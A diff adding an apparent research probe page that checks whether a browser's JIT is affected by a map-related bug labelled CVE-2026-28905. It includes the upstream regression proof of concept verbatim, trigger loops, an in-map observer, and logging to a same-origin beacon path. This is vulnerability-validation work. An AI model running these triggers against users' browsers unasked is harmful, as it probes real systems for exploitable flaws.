@@ -1,0 +1,244 @@
+<!--
+  p834: CVE-2026-28905 dense-source in-map observer
+
+  Why this exists
+  ---------------
+  p665/p666 checked the map result AFTER map returned, with a classifier
+  ("not undefined") that could not fail. The remaining untested shape named in
+  findings/WEBKIT_CVE_2026_28905_PROBE_VALIDITY_AUDIT_2026-11-06.md is the
+  upstream dense-source PoC, which exercises materialization DURING map.
+
+  This probe observes the map result while map is still running.
+
+  How in-map observation works
+  ----------------------------
+  Array.prototype.map creates its result through the species constructor before
+  the loop starts. A subclass with the default species therefore has its
+  constructor invoked with the result array as `this`, and stashing that
+  reference lets the callback inspect the live result at the moment of the
+  trigger. On a dense source every slot at an index the loop has not reached
+  must still be a hole: nothing has written it yet. An own value at such a
+  future index is the materialization signature p665 could not see.
+
+  Arms
+  ----
+    1  dense post-map exact check: every slot compared with the exact callback
+       return for that index; any other value is a divergence (sound version of
+       the p665 classifier, which accepted "not undefined")
+    2  dense in-map observer: subclass species capture, inspect not-yet-written
+       slots from inside the callback, then verify the capture really is the
+       returned array
+    3  the upstream regression PoC verbatim
+
+  Limits, stated up front
+  -----------------------
+  A custom species/subclass may push map onto the generic path in JSC. A clean
+  in-map result is then uninformative about the FTL fast path; the probe reports
+  timing and capture state so that cannot be mistaken for a negative. Reading
+  the live result from inside the callback can itself deopt the loop, which is
+  recorded rather than hidden.
+
+  CRASH_CLASS: LOW. Renderer-only; no native, no kernel, no writes.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p834</title></head>
+<body>p834: CVE-2026-28905 dense-source in-map observer
+<pre id="log" style="color:#0f0;background:#000;font:12px monospace;padding:8px;white-space:pre-wrap"></pre>
+<script>
+(function(){
+'use strict';
+var L=document.getElementById('log'), bQ=[];
+function emit(t,m){var s=t+(m!==undefined?' '+m:''); L.textContent+=s+'\n'; bQ.push(s); flush();}
+function flush(){
+  if(!bQ.length) return;
+  var b=bQ.splice(0,bQ.length);
+  for(var i=0;i<b.length;i++){
+    try{var x=new XMLHttpRequest();x.open('GET','/beacon/P834-'+encodeURIComponent(b[i]),false);x.send();}catch(e){}
+  }
+}
+window.onerror=function(m){emit('ERR',String(m).slice(0,120));flush();};
+
+var f64=new Float64Array(1), u8=new Uint8Array(f64.buffer);
+function d2hex(d){f64[0]=d;var h='';for(var i=7;i>=0;i--)h+=('0'+u8[i].toString(16)).slice(-2);return h;}
+function own(o,k){return Object.prototype.hasOwnProperty.call(o,k);}
+function fmt(v){
+  if(typeof v==='number') return 'num(0x'+d2hex(v)+')';
+  if(v===null) return 'null';
+  if(v===undefined) return 'undefined';
+  if(typeof v==='object') return 'obj';
+  return typeof v;
+}
+function now(){return (window.performance&&performance.now)?performance.now():Date.now();}
+
+emit('START','v1');flush();
+
+// ================================================================
+// PHASE A: environment
+// ================================================================
+try{
+  var mapSrc=Function.prototype.toString.call(Array.prototype.map);
+  emit('A-MAP', mapSrc.indexOf('[native code]')>=0 ? 'native' : 'REPLACED');
+  // Same optimization-contrast check as p833: identical loop timed in an
+  // optimizable function and in an eval-hostile (never-optimized) function.
+  // The ratio is the engine's own speedup, independent of clock resolution.
+  function jtick(){var m=1e9,p=now();for(var i=0;i<4000;i++){var q=now();if(q>p&&q-p<m)m=q-p;if(m<0.01)break;}return m;}
+  var jtk=jtick();
+  var JNORM=new Function('n','var s=0;for(var i=0;i<n;i++)s=(s+i*3)|0;return s;');
+  var JHOST=new Function('n','var s=0;for(var i=0;i<n;i++)s=(s+i*3)|0;eval("");return s;');
+  var jn=200000, jt, jbest=1e9, jk;
+  for(jk=0;jk<8;jk++){jt=now(); JHOST(jn); jt=now()-jt; if(jt<jbest) jbest=jt;}
+  while(jbest<15 && jn<268435456){ jn*=2; jbest=1e9; for(jk=0;jk<6;jk++){jt=now(); JHOST(jn); jt=now()-jt; if(jt<jbest) jbest=jt;} }
+  for(jk=0;jk<300;jk++) JNORM(jn);
+  var jh=1e9, jnm=1e9;
+  for(jk=0;jk<30;jk++){jt=now(); JHOST(jn); jt=now()-jt; if(jt<jh) jh=jt;}
+  for(jk=0;jk<30;jk++){jt=now(); JNORM(jn); jt=now()-jt; if(jt<jnm) jnm=jt;}
+  var jr=jnm>0?(jh/jnm):0;
+  emit('A-CLOCK','tick='+jtk.toFixed(3)+'ms,n='+jn+',hostileMin='+jh.toFixed(2)+'ms,normMin='+jnm.toFixed(2)+'ms');
+  emit('A-JITRATIO',jr.toFixed(2));
+  emit('A-JIT', jr>=2.0 ? 'JIT-CONFIRMED (interpreter '+jr.toFixed(1)+'x slower than optimized code)'
+             : (jr>0 && jr<=1.6) ? 'JIT-OFF (optimized code no faster than the eval-hostile reference)'
+             : 'JIT-UNKNOWN (ratio '+jr.toFixed(2)+')');
+  emit('A-JITFEAT','wasm='+(typeof WebAssembly)+',sab='+(typeof SharedArrayBuffer));
+}catch(e){emit('A-ERR',e.name+':'+e.message);}
+flush();
+
+// ================================================================
+// PHASE B: dense post-map exact check
+// The p665 classifier accepted any non-undefined value. Here every slot is
+// compared with the callback's actual return for that index.
+// ================================================================
+try{
+  var LEN=8;
+  function exactRun(trig, mode){
+    var calls=0, fired=0;
+    var arr=[1,2,3,4,5,6,7,8];
+    var res=arr.map(function(elem, idx){
+      calls++;
+      if(idx===trig){
+        fired=1;
+        if(mode===1) return {tag:1};          // type change -> OSR exit
+        if(mode===2) return arguments[2];     // source array (object)
+      }
+      return elem*2;
+    });
+    return {r:res,a:arr,calls:calls,fired:fired,mode:mode,trig:trig};
+  }
+  for(var w=0;w<4000;w++) exactRun(-1,0);
+  var div=0, holes=0, firedN=0, shown=0;
+  for(var t=0;t<80;t++){
+    var trig=t%LEN, mode=1+(t%2);
+    var out=exactRun(trig,mode);
+    if(out.fired) firedN++;
+    if(out.calls!==LEN) emit('B-CALLS','trial='+t+',calls='+out.calls+',len='+LEN);
+    for(var j=0;j<LEN;j++){
+      var expect=(j===trig) ? (mode===1 ? 'obj' : 'src') : (j+1)*2;
+      if(!own(out.r,j)){ holes++; continue; }
+      var v=out.r[j], bad=false;
+      if(expect==='obj') bad=!(v&&typeof v==='object'&&v.tag===1);
+      else if(expect==='src') bad=(v!==out.a);
+      else bad=!(typeof v==='number'&&v===expect);
+      if(bad){ div++; if(shown<12){emit('B-DIV','trial='+t+',idx='+j+',got='+fmt(v)+',expect='+(expect==='obj'?'object':expect));shown++;} }
+    }
+  }
+  emit('B-RESULT','trials=80,triggerFired='+firedN+',divergentSlots='+div+',holes='+holes);
+  emit('B-VERDICT', div===0 ? 'POST-EXACT-CLEAN' : 'POST-DIVERGENCE n='+div);
+}catch(e){emit('B-ERR',e.name+':'+e.message);}
+flush();
+
+// ================================================================
+// PHASE C: in-map observer via species capture.
+// `cap` receives the live result array from the subclass constructor, so the
+// callback can inspect slots the loop has not reached.
+// ================================================================
+try{
+  var cap=null, capCount=0;
+  var Obs = (function(){
+    function C(n){ var self=Reflect.construct(Array,[n],C); cap=self; capCount++; return self; }
+    C.prototype=Object.create(Array.prototype);
+    C.prototype.constructor=C;
+    Object.setPrototypeOf(C, Array);
+    return C;
+  })();
+
+  function inMapRun(trig){
+    cap=null;
+    var src=new Obs(LEN);
+    for(var i=0;i<LEN;i++) src[i]=i+1;
+    cap=null; // only the species construction during map may set this
+    var obs={futureOwn:0, futureVals:[], pastBad:0, sawHoleArray:0, capAtTrig:false};
+    var res=src.map(function(elem, idx){
+      if(idx===trig && cap){
+        obs.capAtTrig=true;
+        var future=[], pastMiss=0, holesSeen=0;
+        for(var j=0;j<LEN;j++){
+          if(j<idx){
+            if(!own(cap,j) || cap[j]!==(j+1)*2) pastMiss++;
+          } else if(j>idx){
+            if(own(cap,j)){ obs.futureOwn++; if(obs.futureVals.length<8) obs.futureVals.push(j+'='+fmt(cap[j])); }
+            else holesSeen++;
+          }
+        }
+        obs.pastBad=pastMiss; obs.sawHoleArray=holesSeen;
+      }
+      return elem*2;
+    });
+    obs.same=(cap===res);
+    obs.r=res;
+    return obs;
+  }
+
+  for(var w2=0;w2<5000;w2++) inMapRun(-1);
+
+  var capOk=0, futureTotal=0, pastBadTotal=0, sameCount=0, trials=60, shown2=0;
+  for(var t2=0;t2<trials;t2++){
+    var o=inMapRun(t2%(LEN-1)); // trigger 0..6, so at least one future index exists
+    if(o.capAtTrig) capOk++;
+    if(o.same) sameCount++;
+    futureTotal+=o.futureOwn;
+    pastBadTotal+=o.pastBad;
+    for(var k=0;k<o.futureVals.length && shown2<12;k++){ emit('C-FUTURE-WRITTEN','trial='+t2+','+o.futureVals[k]); shown2++; }
+  }
+  emit('C-CAPTURE','speciesConstructed='+capCount+',capturedAtTrigger='+capOk+'/'+trials+',capturedIsResult='+sameCount+'/'+trials);
+  emit('C-RESULT','trials='+trials+',futureOwn='+futureTotal+',pastSlotMismatch='+pastBadTotal);
+  emit('C-VERDICT',
+    (sameCount===0) ? 'UNINFORMATIVE-CAPTURE-MISS (species not used; generic path)'
+    : (futureTotal===0 ? 'INMAP-CLEAN (no slot written ahead of the loop)' : 'INMAP-FUTURE-WRITTEN n='+futureTotal));
+}catch(e){emit('C-ERR',e.name+':'+e.message);}
+flush();
+
+// ================================================================
+// PHASE D: upstream regression PoC verbatim
+// Every callback returns the source array, so every non-zero slot of the
+// result must be that same array. Anything else is a divergence.
+// ================================================================
+try{
+  function opt(){
+    var arr=[0,0,0,0,0,0,0];
+    function f(){ arr[0]; (0)[0]; return arr; }
+    var ret=arr.map(f);
+    ret[0]=1;
+    return {ret:ret,arr:arr};
+  }
+  for(var w3=0;w3<5000;w3++) opt();
+
+  var bad=0, checked=0, shown3=0;
+  for(var t3=0;t3<60;t3++){
+    var o3=opt();
+    for(var j3=0;j3<o3.ret.length;j3++){
+      checked++;
+      if(j3===0){
+        if(o3.ret[0]!==1){ bad++; if(shown3<10){emit('D-DIV','trial='+t3+',idx=0,got='+fmt(o3.ret[0])+',expect=1');shown3++;} }
+      } else if(o3.ret[j3]!==o3.arr){
+        bad++;
+        if(shown3<10){emit('D-DIV','trial='+t3+',idx='+j3+',got='+fmt(o3.ret[j3])+',expect=source-array');shown3++;}
+      }
+    }
+  }
+  emit('D-RESULT','trials=60,slotsChecked='+checked+',divergent='+bad);
+  emit('D-VERDICT', bad===0 ? 'UPSTREAM-POC-CLEAN' : 'UPSTREAM-POC-DIVERGENCE n='+bad);
+}catch(e){emit('D-ERR',e.name+':'+e.message);}
+flush();
+
+emit('DONE','p834-complete');flush();
+})();
+</script>
+</body></html>
